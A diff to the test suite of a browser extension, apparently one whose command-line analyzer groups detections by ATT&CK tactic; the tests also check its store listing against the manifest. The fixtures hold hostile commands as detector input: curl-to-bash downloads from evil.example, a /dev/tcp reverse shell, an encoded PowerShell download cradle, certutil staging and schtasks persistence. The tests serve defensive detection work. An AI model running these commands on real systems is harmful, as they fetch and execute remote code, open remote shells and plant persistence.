@@ -501,7 +501,7 @@ async function main() {
   const manifest = JSON.parse(fs.readFileSync(path.join(root, 'manifest.json'), 'utf8'));
   const pkg = JSON.parse(fs.readFileSync(path.join(root, 'package.json'), 'utf8'));
   const changelog = fs.readFileSync(path.join(root, 'CHANGELOG.md'), 'utf8');
-  const storeListing = fs.readFileSync(path.join(root, 'docs', 'STORE_LISTING.md'), 'utf8');
+  const storeListing = fs.readFileSync(path.join(root, 'STORE_LISTING.md'), 'utf8');
 
   await test('package.json version matches the manifest', () => {
     assert.strictEqual(pkg.version, manifest.version,
@@ -520,7 +520,32 @@ async function main() {
 
   await test('store listing header reflects the manifest version', () => {
     assert.ok(storeListing.includes(`reflecting v${manifest.version}`),
-      `docs/STORE_LISTING.md header must say 'reflecting v${manifest.version}'`);
+      `STORE_LISTING.md header must say 'reflecting v${manifest.version}'`);
+  });
+
+  // STORE_LISTING.md is pasted into the store dashboards verbatim, so the
+  // permission and host lists, and the summary, must match the shipped manifest.
+  await test('store listing host list matches manifest host_permissions exactly', () => {
+    const sec = storeListing.split('## 4. Permissions reference')[1] || '';
+    const block = (sec.split('**Host permissions**')[1] || '').split('```')[1] || '';
+    const listed = block.split('\n').map((l) => l.trim()).filter(Boolean);
+    assert.deepStrictEqual(listed, manifest.host_permissions,
+      'STORE_LISTING.md section 4 host block must equal manifest.json host_permissions (same order)');
+  });
+
+  await test('store listing permission table matches manifest permissions exactly', () => {
+    const sec = (storeListing.split('## 4. Permissions reference')[1] || '').split('**Host permissions**')[0];
+    const listed = [...sec.matchAll(/^\| `([A-Za-z]+)` \|/gm)].map((m) => m[1]).sort();
+    assert.deepStrictEqual(listed, [...manifest.permissions].sort());
+    for (const p of manifest.permissions) {
+      assert.ok(storeListing.includes(`**${p}**\n\n\`\`\``), `missing privacy-tab justification block for ${p}`);
+    }
+  });
+
+  await test('store listing summary equals manifest description and fits 132 chars', () => {
+    const block = (storeListing.split('**Summary**')[1] || '').split('```')[1] || '';
+    assert.strictEqual(block.trim(), manifest.description);
+    assert.ok(manifest.description.length <= 132, `description is ${manifest.description.length} chars`);
   });
 
   await test('manifest declares the Chrome side panel at popup.html', () => {
@@ -765,22 +790,24 @@ async function main() {
       const r = toolkit.analyzeCommandLine(text);
       assert.strictEqual(r.matched.length, 0, `"${text}" should match no rules: ` +
         r.matched.map((m) => m.id).join(','));
-      assert.strictEqual(r.verdict, 'clean');
+      assert.strictEqual(r.observed.length, 0);
+      assert.strictEqual(r.summary, 'No known techniques matched. Absence of a match is not evidence of safety.');
     }
   });
 
-  await test('cmdline: encoded PowerShell is high risk', () => {
+  await test('cmdline: encoded PowerShell is listed under Defense evasion', () => {
     const r = toolkit.analyzeCommandLine('powershell -nop -w hidden -encodedcommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA');
     assert.ok(r.matched.some((m) => m.id === 'ps-encodedcommand'), 'encodedcommand rule must fire');
     assert.ok(r.matched.some((m) => m.id === 'ps-stealth-flags'), 'stealth flags rule must fire');
-    assert.strictEqual(r.verdict, 'suspicious');
+    const evasion = r.groups.find((g) => g.tactic === 'Defense evasion');
+    assert.ok(evasion && evasion.hits.some((h) => h.id === 'ps-encodedcommand'), 'encoded command sits under Defense evasion');
   });
 
   await test('cmdline: caret-split curl|bash is caught after normalization', () => {
     const r = toolkit.analyzeCommandLine('c^u^r^l -s http://evil.example/x.sh | b^a^s^h');
     assert.ok(r.matched.some((m) => m.id === 'curl-pipe-shell'), 'curl|bash must match through carets');
     assert.ok(r.findings.some((f) => /caret/i.test(f.title)), 'caret obfuscation must be reported');
-    assert.strictEqual(r.verdict, 'malicious');
+    assert.strictEqual(r.observed[0].id, 'curl-pipe-shell', 'the most notable technique is listed first');
   });
 
   await test('cmdline: camelCase IEX download cradle is caught', () => {
@@ -788,40 +815,43 @@ async function main() {
     assert.ok(r.matched.some((m) => m.id === 'ps-iex'), 'IEX must match case-insensitively');
     assert.ok(r.matched.some((m) => m.id === 'webclient-download'), 'download cradle must match');
     assert.ok(r.findings.some((f) => /mixed-case/i.test(f.title)), 'mixed-case spelling must be reported');
-    assert.strictEqual(r.verdict, 'malicious');
+    const tactics = r.groups.map((g) => g.tactic);
+    assert.ok(tactics.includes('Execution') && tactics.includes('Command and control') && tactics.includes('Defense evasion'), tactics.join(','));
   });
 
   await test('cmdline: certutil staging from TEMP matches two rules', () => {
     const r = toolkit.analyzeCommandLine('certutil -urlcache -f http://evil.example/p.exe %TEMP%\\p.exe');
     assert.ok(r.matched.some((m) => m.id === 'certutil-fetch'));
     assert.ok(r.matched.some((m) => m.id === 'exec-from-userdir'));
-    // One high + one medium stays below the high-risk bar: suspicious.
-    assert.strictEqual(r.verdict, 'suspicious');
+    assert.strictEqual(r.matched.find((m) => m.id === 'certutil-fetch').tactic, 'Command and control');
+    assert.strictEqual(r.matched.find((m) => m.id === 'exec-from-userdir').tactic, 'Execution');
   });
 
   await test('cmdline: bash reverse shell via /dev/tcp', () => {
     const r = toolkit.analyzeCommandLine('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1');
     assert.ok(r.matched.some((m) => m.id === 'reverse-shell-tcp'));
-    assert.strictEqual(r.verdict, 'suspicious');
+    assert.ok(/^Observed: \d+ techniques? \(Reverse shell callback/.test(r.summary), r.summary);
   });
 
-  await test('cmdline: curl|bash is critical', () => {
+  await test('cmdline: curl|bash is listed first under Execution', () => {
     const r = toolkit.analyzeCommandLine('curl -sSL https://get.evil.example/x | sudo bash');
     assert.ok(r.matched.some((m) => m.id === 'curl-pipe-shell' && m.sev === 'critical'));
-    assert.strictEqual(r.verdict, 'malicious');
+    assert.strictEqual(r.observed[0].id, 'curl-pipe-shell');
+    assert.strictEqual(r.groups[0].tactic, 'Execution');
   });
 
   await test('cmdline: schtasks persistence from Public dir', () => {
     const r = toolkit.analyzeCommandLine('schtasks /create /tn upd /tr C:\\Users\\Public\\u.exe /sc onlogon');
     assert.ok(r.matched.some((m) => m.id === 'schtasks-create'));
-    // High + medium: suspicious, not high risk — a scheduled task alone can be admin work.
-    assert.strictEqual(r.verdict, 'suspicious');
+    const persistence = r.groups.find((g) => g.tactic === 'Persistence');
+    assert.ok(persistence && persistence.hits.some((h) => h.id === 'schtasks-create'));
   });
 
-  await test('cmdline: single medium signal lands on review, not suspicious', () => {
+  await test('cmdline: a single technique gives a one-technique summary', () => {
     const r = toolkit.analyzeCommandLine('klist purge');
     assert.ok(r.matched.some((m) => m.id === 'kerberos-purge'));
-    assert.strictEqual(r.verdict, 'review', 'one medium hit is review-level');
+    assert.strictEqual(r.summary, 'Observed: 1 technique (Kerberos tickets purged)');
+    assert.strictEqual(r.groups.map((g) => g.tactic).join(','), 'Defense evasion');
   });
 
   await test('cmdline: looksLikeCommandLine gates the auto-offer', () => {
@@ -855,15 +885,18 @@ async function main() {
     const b64 = Buffer.from(payload, 'utf16le').toString('base64');
     const r = toolkit.analyzeCommandLine('powershell -encodedcommand ' + b64);
     assert.ok(r.findings.some((f) => /Decoded Base64/i.test(f.title)), 'decoded-payload finding must appear');
-    assert.ok(r.matched.some((m) => m.id === 'cradle-combo'), 'rules must match through the decoded payload');
-    assert.strictEqual(r.verdict, 'malicious');
+    assert.ok(r.matched.some((m) => m.id === 'cradle-combo' && /decoded layer/.test(m.via)), 'rules must match through the decoded payload');
+    const decoded = r.groups.find((g) => g.tactic === 'Decoded content');
+    assert.ok(decoded, 'decoded payload gets its own group');
+    assert.strictEqual(r.groups[r.groups.length - 1].tactic, 'Decoded content', 'reading aids sort after techniques');
+    assert.ok(!r.observed.some((h) => h.tactic === 'Decoded content'), 'a decoded layer is not counted as a technique');
     assert.ok(r.iocs.some((i) => i.value.includes('evil.example')), 'decoded IOC must reach the pivot list');
   });
 
   await test('cmdline: plain URL input yields indicators with no findings', () => {
     const r = toolkit.analyzeCommandLine('start http://example.com/page');
     assert.strictEqual(r.matched.length, 0, 'start + URL is not a finding');
-    assert.strictEqual(r.verdict, 'clean');
+    assert.strictEqual(r.observed.length, 0);
     assert.ok(r.iocs.length >= 1, 'URL must still be offered as a pivot');
   });
 
@@ -949,13 +982,67 @@ async function main() {
     const fired = new Set(r.matched.map((m) => m.id));
     const missing = toolkit.CMDLINE_RULES.filter((rule) => !fired.has(rule.id)).map((rule) => rule.id);
     assert.strictEqual(missing.join(','), '', 'rules without a fixture');
-    assert.strictEqual(r.verdict, 'malicious');
-    assert.strictEqual(r.score, 100);
+    assert.strictEqual(r.verdict, undefined, 'no overall verdict');
+    assert.strictEqual(r.score, undefined, 'no overall score');
+    assert.ok(r.summary.startsWith(`Observed: ${r.observed.length} techniques (`), r.summary);
+    // Groups are ordered by their most notable finding; within a group the
+    // internal weight orders hits (critical before high before medium ...).
+    const w = toolkit.CMDLINE_SEVERITY_WEIGHT;
+    for (const g of r.groups) {
+      for (let i = 1; i < g.hits.length; i++) {
+        assert.ok((w[g.hits[i - 1].sev] || 0) >= (w[g.hits[i].sev] || 0), `${g.tactic} order`);
+      }
+    }
     // Every obfuscation finding plus the decoded-payload block.
     for (const title of ['Caret insertion', 'Backtick escaping', 'Mixed-case spelling', 'Decoded Base64 payload']) {
       assert.ok(r.findings.some((f) => f.title.startsWith(title)), title + ' finding missing');
     }
     assert.ok(r.iocs.length >= 5, 'blob must yield pivot indicators');
+  });
+
+  await test('cmdline: every rule carries an ATT&CK tactic that matches its technique', () => {
+    const TACTICS = new Set(['Execution', 'Persistence', 'Privilege escalation', 'Defense evasion', 'Credential access',
+      'Discovery', 'Lateral movement', 'Command and control', 'Exfiltration', 'Impact']);
+    for (const rule of toolkit.CMDLINE_RULES) {
+      assert.ok(TACTICS.has(rule.tactic), `${rule.id}: tactic "${rule.tactic}"`);
+      assert.ok(/^T\d{4}(\.\d{3})?$/.test(rule.mitre), `${rule.id}: technique id`);
+    }
+    // Spot checks against ATT&CK: technique -> tactic.
+    const byId = Object.fromEntries(toolkit.CMDLINE_RULES.map((r) => [r.id, r]));
+    assert.strictEqual(byId['schtasks-create'].tactic, 'Persistence');
+    assert.strictEqual(byId['lsass-dump'].tactic, 'Credential access');
+    assert.strictEqual(byId['certutil-fetch'].tactic, 'Command and control');
+    assert.strictEqual(byId['recon-host'].tactic, 'Discovery');
+    assert.strictEqual(byId['rclone-exfil'].tactic, 'Exfiltration');
+    assert.strictEqual(byId['shadow-delete'].tactic, 'Impact');
+    assert.strictEqual(byId['reg-run-key'].mitre, 'T1547.001', 'Run keys are T1547.001 (T1547.010 is Port Monitors)');
+  });
+
+  await test('cmdline: findings are grouped by tactic, groups ordered by their most notable finding', () => {
+    const r = toolkit.analyzeCommandLine('whoami /all & schtasks /create /tn t /tr C:\\x.exe /sc onlogon & IEX (New-Object Net.WebClient).DownloadString("http://evil.example/a.ps1")');
+    const tactics = r.groups.map((g) => g.tactic);
+    assert.strictEqual(tactics[0], 'Execution', 'IEX + download (critical) leads: ' + tactics);
+    assert.ok(tactics.indexOf('Persistence') < tactics.indexOf('Discovery'), 'high before low: ' + tactics);
+    for (const g of r.groups) for (const h of g.hits) assert.strictEqual(h.tactic, g.tactic);
+    assert.strictEqual(r.observed[0].id, 'cradle-combo');
+  });
+
+  await test('cmdline: rendered output has a summary line and tactic groups, no verdict, score or severity', () => {
+    const verdictEl = popup.document.getElementById('cmdLineVerdict');
+    const out = popup.document.getElementById('cmdLineResults');
+    {
+      toolkit._renderCommandLineResults(toolkit.analyzeCommandLine('powershell -nop -w hidden -enc ' + Buffer.from("iex (New-Object Net.WebClient).DownloadString('http://evil.example/a.ps1')", 'utf16le').toString('base64')));
+      const text = (verdictEl.innerHTML + out.innerHTML).replace(/<[^>]+>/g, ' ');
+      assert.ok(/Observed: \d+ techniques/.test(verdictEl.innerHTML), verdictEl.innerHTML);
+      assert.ok(/class="cmdline-tactic"[^>]*data-tactic="Execution"/.test(out.innerHTML), 'Execution group');
+      assert.ok(/data-tactic="Defense evasion"/.test(out.innerHTML), 'Defense evasion group');
+      assert.ok(!/\brisk\b|high risk|score \d+\/100|\b(?:critical|high|medium|low)\b(?=\s*<\/span>)/i.test(verdictEl.innerHTML + out.innerHTML), 'no risk, score or severity tags');
+      assert.ok(!/cmdline-sev|row-status-chip/.test(verdictEl.innerHTML + out.innerHTML), 'no severity or verdict chip markup');
+      assert.ok(!/\b(?:safe|clean)\b/i.test(text.replace(/not evidence of safety/g, '')), 'no own judgment words');
+      toolkit._renderCommandLineResults(toolkit.analyzeCommandLine('git status'));
+      assert.ok(/No known techniques matched\. Absence of a match is not evidence of safety\./.test(verdictEl.innerHTML));
+      assert.ok(/No known techniques matched\. Absence of a match is not evidence of safety\./.test(out.innerHTML));
+    }
   });
 
   console.log(' [PASS] Command Line Analyzer');
